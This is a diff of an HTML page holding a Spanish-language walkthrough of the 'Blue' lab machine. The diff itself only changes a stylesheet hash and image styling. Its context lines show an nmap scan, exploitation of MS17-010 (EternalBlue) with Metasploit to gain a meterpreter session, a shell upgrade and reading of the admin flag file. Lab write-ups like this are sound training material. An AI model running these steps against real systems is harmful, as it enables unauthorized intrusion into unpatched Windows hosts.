@@ -67,7 +67,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -225,9 +225,9 @@
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.10.10.40 -oG allPorts
 </span></span></code></pre></div><p>En el escaneo nos dice el SO:`Windows 7 professional 7601</p>
-<img alt="Captura de Blue Machine: Enumeración Nmap" width="1081" height="657" decoding="async" src="/images/Pasted image 20251104120942.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Blue Machine: Enumeración Nmap" width="1081" height="657" decoding="async" src="/images/Pasted image 20251104120942.png">
 <p>Si buscamos por vulnerabilidades para la versión de SO, nos aparece MS17-010, y post relacionados con eternalblue</p>
-<img alt="Captura de Blue Machine: Enumeración Nmap" width="1064" height="646" loading="lazy" decoding="async" src="/images/Pasted image 20251104121005.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Blue Machine: Enumeración Nmap" width="1064" height="646" loading="lazy" decoding="async" src="/images/Pasted image 20251104121005.png">
 <h1 id="explotamos-smb">
   Explotamos SMB
   <a class="heading-link" href="#explotamos-smb">
@@ -240,13 +240,13 @@
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msfconsole
 </span></span><span style="display:flex;"><span>search eternal
 </span></span></code></pre></div><p>y nos aparecen las siguientes opciones, usaremos la opción 2</p>
-<img alt="Captura de Blue Machine: Explotamos SMB" width="1821" height="727" loading="lazy" decoding="async" src="/images/Pasted image 20251104121151.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Blue Machine: Explotamos SMB" width="1821" height="727" loading="lazy" decoding="async" src="/images/Pasted image 20251104121151.png">
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>use <span style="color:#a5d6ff">2</span>
 </span></span><span style="display:flex;"><span>show options
 </span></span></code></pre></div><p>En las opciones debemos poner el <code>RHOSTS</code> y <code>LPORT</code></p>
-<img alt="Captura de Blue Machine: Explotamos SMB" width="714" height="114" loading="lazy" decoding="async" src="/images/Pasted image 20251104121257.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Blue Machine: Explotamos SMB" width="714" height="114" loading="lazy" decoding="async" src="/images/Pasted image 20251104121257.png">
 <p>Y luego le damos a <code>run</code> y conseguimos una session de meterpreter</p>
-<img alt="Captura de Blue Machine: Explotamos SMB" width="1905" height="689" loading="lazy" decoding="async" src="/images/Pasted image 20251104121632.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Blue Machine: Explotamos SMB" width="1905" height="689" loading="lazy" decoding="async" src="/images/Pasted image 20251104121632.png">
 <h1 id="tratamos-la-consola">
   Tratamos la consola
   <a class="heading-link" href="#tratamos-la-consola">
@@ -258,14 +258,14 @@
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>background
 </span></span><span style="display:flex;"><span>search shell_to_meterpreter
 </span></span><span style="display:flex;"><span>use <span style="color:#a5d6ff">0</span>
-</span></span></code></pre></div><img alt="Captura de Blue Machine: Tratamos la consola" width="1139" height="299" loading="lazy" decoding="async" src="/images/Pasted image 20251104121917.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Blue Machine: Tratamos la consola" width="1139" height="299" loading="lazy" decoding="async" src="/images/Pasted image 20251104121917.png">
 <p>Usamos la session 1 y le damos a run</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>set SESSION <span style="color:#a5d6ff">1</span>
 </span></span><span style="display:flex;"><span>run
 </span></span></code></pre></div><p>Utilizamos <code>sessions -l</code> para ver las sessiones y utilizamos <code>session -i 2</code> para escogerla</p>
-<img alt="Captura de Blue Machine: Tratamos la consola" width="1221" height="293" loading="lazy" decoding="async" src="/images/Pasted image 20251104122609.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Blue Machine: Tratamos la consola" width="1221" height="293" loading="lazy" decoding="async" src="/images/Pasted image 20251104122609.png">
 <p>Usamos una shell y vemos que tenemos priv de admin</p>
-<img alt="Captura de Blue Machine: Tratamos la consola" width="660" height="199" loading="lazy" decoding="async" src="/images/Pasted image 20251104122633.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Blue Machine: Tratamos la consola" width="660" height="199" loading="lazy" decoding="async" src="/images/Pasted image 20251104122633.png">
 <h1 id="flag-de-user">
   Flag de user
   <a class="heading-link" href="#flag-de-user">
@@ -288,7 +288,7 @@
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cd <span style="color:#79c0ff">\
 </span></span></span><span style="display:flex;"><span>dir <span style="color:#a5d6ff">&#34;root.txt&#34;</span> /s /b
 </span></span><span style="display:flex;"><span>type C:<span style="color:#79c0ff">\U</span>sers<span style="color:#79c0ff">\A</span>dministrator<span style="color:#79c0ff">\D</span>esktop<span style="color:#79c0ff">\r</span>oot.txt
-</span></span></code></pre></div><img alt="Captura de Blue Machine: Flag de root" width="494" height="269" loading="lazy" decoding="async" src="/images/Pasted image 20251104122934.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Blue Machine: Flag de root" width="494" height="269" loading="lazy" decoding="async" src="/images/Pasted image 20251104122934.png">
 
       </div>
 
